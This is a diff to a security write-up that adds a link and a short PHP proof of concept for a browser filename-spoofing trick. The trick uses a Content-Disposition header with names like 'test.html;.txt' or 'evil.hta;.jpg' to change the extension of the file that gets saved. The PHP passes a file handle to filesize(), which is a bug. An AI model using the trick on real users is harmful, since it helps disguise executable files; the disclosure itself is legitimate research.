@@ -15,6 +15,24 @@ Content-Disposition: attachment; filename="evil.hta;.jpg"
 
 Our actual file is saved to our system as evil.hta
 
+Give it a try:
+Open your favorite browser and see what happens when you access this url:
+
+https://www.aswsec.com/pub-release/filetype/poc.php
+
+Proof of concept code
+```php
+<?php
+$fp = @fopen('test.txt','r');
+header('Content-Type: "text/plain"');
+header('Content-Disposition: attachment; filename="test.html;.txt"');
+header("Content-Length:".filesize($fp));
+fpassthru($fp);
+fclose($fp)
+?>
+
+```
+
 ## Not all periods are exactly the same
 
 While a . and %2e are . that doesn't make them the same programmatically. 
